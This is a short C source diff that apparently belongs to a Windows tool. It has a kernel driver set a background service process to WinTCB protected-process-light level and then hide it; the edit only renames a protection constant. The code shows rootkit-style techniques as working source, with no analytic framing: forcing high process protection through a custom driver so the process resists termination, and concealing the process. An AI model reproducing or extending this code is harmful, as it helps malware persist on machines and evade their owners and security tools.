@@ -393,7 +393,7 @@ static void CmdInit(HINSTANCE hInst) {
             DWORD bytes=0; HANDLE pidHandle=(HANDLE)(ULONG_PTR)bgSrvPid;
             DeviceIoControl(hAux,IOCTL_AUX_SET_BGSRV_PID,&pidHandle,sizeof(pidHandle),NULL,0,&bytes,NULL);
             LogOutput(L"[OK] BgSrv PID registered with Auxiliary.\n");
-            AUX_PROTECTION_INPUT prot; ZeroMemory(&prot,sizeof(prot)); prot.Pid=pidHandle; prot.ProtectionLevel=PROTECTION_LEVEL_WINTCB;
+            AUX_PROTECTION_INPUT prot; ZeroMemory(&prot,sizeof(prot)); prot.Pid=pidHandle; prot.ProtectionLevel=AUX_PROTECTION_LEVEL_WINTCB;
             if(DeviceIoControl(hAux,IOCTL_AUX_SET_PROTECTION,&prot,sizeof(prot),NULL,0,&bytes,NULL)) LogOutput(L"[OK] BgSrv set to WinTCB protected (PPL).\n");
             else LogOutput(L"[WARN] Set WinTCB protection failed: %lu\n", GetLastError());
             AUX_HIDE_INPUT hide; ZeroMemory(&hide,sizeof(hide)); hide.Pid=pidHandle;
